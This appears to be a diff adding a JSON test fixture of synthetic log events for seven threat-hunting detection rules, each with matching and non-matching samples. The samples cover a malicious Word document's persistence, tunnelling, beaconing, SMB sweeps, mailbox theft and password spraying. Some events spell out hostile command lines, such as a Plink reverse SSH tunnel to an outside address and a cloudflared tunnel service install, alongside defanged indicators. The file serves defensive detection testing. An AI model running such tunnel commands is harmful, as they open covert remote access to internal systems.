@@ -1,0 +1,109 @@
+{
+ "H1": {
+  "hit": [
+   {"name": "Word saves the lure as a startup template", "events": [
+    {"_index": "logs-endpoint.events.file-*", "host.name": "ws1", "user.name": "eng", "event.action": "creation",
+     "process.name": "WINWORD.EXE", "process.executable": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "file.path": "C:\\Users\\eng\\AppData\\Roaming\\Microsoft\\Word\\STARTUP\\report.dotm"}]}
+  ],
+  "miss": [
+   {"name": "Word updates the normal template", "events": [
+    {"_index": "logs-endpoint.events.file-*", "host.name": "ws1", "user.name": "eng", "event.action": "overwrite",
+     "process.name": "WINWORD.EXE", "process.executable": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "file.path": "C:\\Users\\eng\\AppData\\Roaming\\Microsoft\\Templates\\Normal.dotm"}]}
+  ]
+ },
+ "H2": {
+  "hit": [
+   {"name": "Word starts a hidden shell that runs Plink", "events": [
+    {"_index": "logs-endpoint.events.process-*", "host.name": "ws1", "user.name": "eng",
+     "process.parent.name": "WINWORD.EXE", "process.parent.executable": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "process.name": "cmd.exe", "process.executable": "C:\\Windows\\System32\\cmd.exe",
+     "process.command_line": "cmd.exe /c C:\\Programdata\\plink.exe -ssh -P 443 -pw x -batch kfasd@198.51.100.9 -R 10001:127.0.0.1:8080 > C:\\ProgramData\\temp\\a.txt 2>&1"}]},
+   {"name": "cloudflared installed as a service", "events": [
+    {"_index": "logs-windows.sysmon_operational-*", "host.name": "ws1", "user.name": "eng",
+     "process.parent.name": "cmd.exe", "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+     "process.name": "cloudflared.exe", "process.executable": "C:\\ProgramData\\cloudflared.exe",
+     "process.command_line": "cloudflared.exe service install eyJhIjoiMTIzIiwidCI6IjQ1NiIsInMiOiI3ODkifQ=="}]}
+  ],
+  "miss": [
+   {"name": "user opens a document and runs ssh to a jump host", "events": [
+    {"_index": "logs-endpoint.events.process-*", "host.name": "ws1", "user.name": "eng",
+     "process.parent.name": "explorer.exe", "process.parent.executable": "C:\\Windows\\explorer.exe",
+     "process.name": "WINWORD.EXE", "process.executable": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "process.command_line": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n C:\\Users\\eng\\plan.docx"},
+    {"_index": "logs-endpoint.events.process-*", "host.name": "ws1", "user.name": "eng",
+     "process.parent.name": "powershell.exe", "process.parent.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process.name": "ssh.exe", "process.executable": "C:\\Windows\\System32\\OpenSSH\\ssh.exe",
+     "process.command_line": "ssh.exe -L 8443:intranet:443 admin@jump"}]}
+  ]
+ },
+ "H3": {
+  "hit": [
+   {"name": "macro tries a list of news-like hosts", "events": [
+    {"_index": "logs-endpoint.events.network-*", "_repeat": 12, "@timestamp": -31, "host.name": "ws1", "user.name": "eng",
+     "process.name": "WINWORD.EXE", "dns.question.name": "news{n}.example.test"}]}
+  ],
+  "miss": [
+   {"name": "Word opens a document with two linked images", "events": [
+    {"_index": "logs-endpoint.events.network-*", "@timestamp": -31, "host.name": "ws1", "user.name": "eng", "process.name": "WINWORD.EXE", "dns.question.name": "images.example.test"},
+    {"_index": "logs-endpoint.events.network-*", "@timestamp": -31, "host.name": "ws1", "user.name": "eng", "process.name": "WINWORD.EXE", "dns.question.name": "files.example.test"}]}
+  ]
+ },
+ "H4": {
+  "hit": [
+   {"name": "one workstation reaches SMB on 30 hosts", "events": [
+    {"_index": "logs-endpoint.events.network-*", "_repeat": 30, "@timestamp": -31, "host.name": "ws1", "source.ip": "10.2.0.15",
+     "process.name": "System", "destination.ip": "10.2.0.{n}", "destination.port": 445}]}
+  ],
+  "miss": [
+   {"name": "workstation maps two file servers", "events": [
+    {"_index": "logs-endpoint.events.network-*", "_repeat": 2, "@timestamp": -31, "host.name": "ws1", "source.ip": "10.2.0.15",
+     "process.name": "System", "destination.ip": "10.0.0.{n}", "destination.port": 445}]}
+  ]
+ },
+ "H5": {
+  "hit": [
+   {"name": "exchangelib downloads mailboxes", "events": [
+    {"_index": "logs-iis.access-*", "source.ip": "10.2.0.15", "http.request.method": "POST", "url.path": "/EWS/Exchange.asmx",
+     "user.name": "CORP\\a.karimov", "user_agent.original": "exchangelib/5.4.0 (python-requests/2.31.0)", "http.response.status_code": 200}]}
+  ],
+  "miss": [
+   {"name": "Outlook client uses EWS", "events": [
+    {"_index": "logs-iis.access-*", "source.ip": "10.2.0.40", "http.request.method": "POST", "url.path": "/EWS/Exchange.asmx",
+     "user.name": "CORP\\b.aliyev", "user_agent.original": "Microsoft Office/16.0 (Windows NT 10.0; Microsoft Outlook 16.0.14326; Pro)", "http.response.status_code": 200}]}
+  ]
+ },
+ "H6": {
+  "hit": [
+   {"name": "NTLM logons for many mailboxes from one address", "events": [
+    {"_index": "logs-system.security-*", "_repeat": 8, "@timestamp": -31, "host.name": "exch01", "event.code": "4624", "source.ip": "10.2.0.15",
+     "winlog.event_data.TargetUserName": "user{n}", "winlog.event_data.AuthenticationPackageName": "NTLM", "winlog.event_data.LogonType": "3"}]},
+   {"name": "password spray against OWA", "events": [
+    {"_index": "logs-system.security-*", "_repeat": 25, "@timestamp": -31, "host.name": "exch01", "event.code": "4625", "source.ip": "198.51.100.30",
+     "winlog.event_data.TargetUserName": "staff{n}", "winlog.event_data.LogonType": "8"}]}
+  ],
+  "miss": [
+   {"name": "one user's phone with an old password, and Kerberos logons", "events": [
+    {"_index": "logs-system.security-*", "_repeat": 30, "@timestamp": -31, "host.name": "exch01", "event.code": "4625", "source.ip": "10.2.0.50",
+     "winlog.event_data.TargetUserName": "alex", "winlog.event_data.LogonType": "8"},
+    {"_index": "logs-system.security-*", "_repeat": 10, "@timestamp": -31, "host.name": "exch01", "event.code": "4624", "source.ip": "10.2.0.60",
+     "winlog.event_data.TargetUserName": "user{n}", "winlog.event_data.AuthenticationPackageName": "Kerberos", "winlog.event_data.LogonType": "3"}]}
+  ]
+ },
+ "H7": {
+  "hit": [
+   {"name": "Plink connects to the tunnel server", "events": [
+    {"_index": "logs-endpoint.events.network-*", "host.name": "ws1", "source.ip": "10.2.0.15", "destination.ip": "@refang:5.180.20[.]229", "destination.port": 443}]},
+   {"name": "lookup of the macro server", "events": [
+    {"_index": "logs-endpoint.events.network-*", "host.name": "ws1", "dns.question.name": "@refang:regiontoday[.]com"}]},
+   {"name": "maldoc by hash", "events": [
+    {"_index": "logs-endpoint.events.file-*", "host.name": "ws1", "file.hash.md5": "5dfa47b84bb4738e7ec7b38c9bf853bb"}]}
+  ],
+  "miss": [
+   {"name": "nearby address and a similar domain", "events": [
+    {"_index": "logs-endpoint.events.network-*", "host.name": "ws1", "source.ip": "10.2.0.15", "destination.ip": "@refang:5.180.20[.]22", "destination.port": 443},
+    {"_index": "logs-endpoint.events.network-*", "host.name": "ws1", "dns.question.name": "regiontoday.example.test"}]}
+  ]
+ }
+}
